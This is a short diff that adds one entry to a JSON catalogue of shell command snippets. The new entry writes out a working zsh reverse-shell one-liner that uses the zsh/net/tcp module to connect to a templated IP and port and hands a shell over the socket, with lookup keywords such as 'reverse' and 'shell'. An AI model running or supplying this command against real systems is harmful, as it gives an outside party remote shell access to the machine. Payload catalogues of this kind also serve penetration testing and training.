@@ -1595,5 +1595,20 @@
       "listed",
       "zimfw"
     ]
+  },
+  {
+    "title": "zsh",
+    "description": "Start a zsh reverse shell through the zsh/net/tcp module",
+    "command": "zsh -c 'zmodload zsh/net/tcp && ztcp {{local_ip}} {{port}} && zsh >&$REPLY 2>&$REPLY 0>&$REPLY'",
+    "keywords": [
+      "reverse",
+      "shell",
+      "zsh",
+      "zmodload",
+      "ztcp",
+      "tcp",
+      "net",
+      "module"
+    ]
   }
 ]
